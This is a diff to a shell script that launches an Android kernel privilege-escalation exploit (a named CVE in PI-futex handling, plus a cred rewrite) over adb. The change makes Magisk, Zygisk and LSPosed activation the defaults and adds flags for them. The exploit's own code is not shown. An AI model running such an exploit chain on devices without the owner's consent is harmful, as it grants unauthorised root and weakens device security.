@@ -3,15 +3,16 @@
 # via CVE-2026-43499 (PI-futex proxy-lock rollback) + sigreturn vregs
 # overlay + parked select() fops table, then a cred rewrite.
 #
-#   ./run-root.sh                 # single attached device
+#   ./run-root.sh                 # root + Magisk + Zygisk (auto-detect)
 #   ./run-root.sh -s <serial>     # choose a device
-#   ./run-root.sh -m              # start Magisk's daemon (session root)
-#   ./run-root.sh -m -z           # ... and activate Zygisk (generic)
+#   ./run-root.sh -m              # Magisk only (no Zygisk)
+#   ./run-root.sh -z              # force Zygisk (skip the provider check)
+#   ./run-root.sh -lsp            # force LSPosed recovery (implies -z)
+#   ./run-root.sh -n              # exploit only (no Magisk)
 #   ./run-root.sh -k              # keep the pushed payload on the device
 #   ./run-root.sh -h              # help
 #
-# Self mode keeps SELinux Enforcing. Magisk mode ends with Enforcing too;
-# a reboot clears the session.
+# Root and Magisk modes end with SELinux Enforcing; a reboot clears the session.
 set -euo pipefail
 
 norm() { printf '%s' "$1" | tr '\\' '/'; }
@@ -26,13 +27,17 @@ cd "$ROOT"
 
 SERIAL=""
 KEEP=0
-MAGISK=0
-ZYG=0
+MAGISK=1
+ZYG=1
+FORCE_Z=0
+FORCE_LSP=0
 while [ $# -gt 0 ]; do
     case "$1" in
         -s|--serial) SERIAL=${2:-}; [ -n "$SERIAL" ] || { echo "-s needs a value" >&2; exit 2; }; shift 2 ;;
-        -m|--magisk) MAGISK=1; shift ;;
-        -z|--zygisk) ZYG=1; shift ;;
+        -m|--magisk) MAGISK=1; ZYG=0; shift ;;
+        -z|--zygisk) MAGISK=1; ZYG=1; FORCE_Z=1; shift ;;
+        -lsp|--lsposed) MAGISK=1; ZYG=1; FORCE_LSP=1; shift ;;
+        -n|--self) MAGISK=0; ZYG=0; shift ;;
         -k|--keep) KEEP=1; shift ;;
         -h|--help)
             sed -n '2,15p' "$0" | sed 's/^# \{0,1\}//'
@@ -83,7 +88,7 @@ if [ "$MAGISK" = 1 ]; then
     if [ "$ZYG" = 1 ]; then
         "${ADB[@]}" push scripts/device/magisk-zygisk.sh "$DEV_TMP/magisk-zygisk.sh" >/dev/null
         step "activate zygisk (generic: sepolicy + boot stages + zygote restart)"
-        "${ADB[@]}" shell "/debug_ramdisk/magisk su -c 'sh $DEV_TMP/magisk-zygisk.sh'" || true
+        "${ADB[@]}" shell "/debug_ramdisk/magisk su -c 'FORCE_Z=$FORCE_Z FORCE_LSP=$FORCE_LSP sh $DEV_TMP/magisk-zygisk.sh'" || true
         sleep 2
     fi
     step "verify"
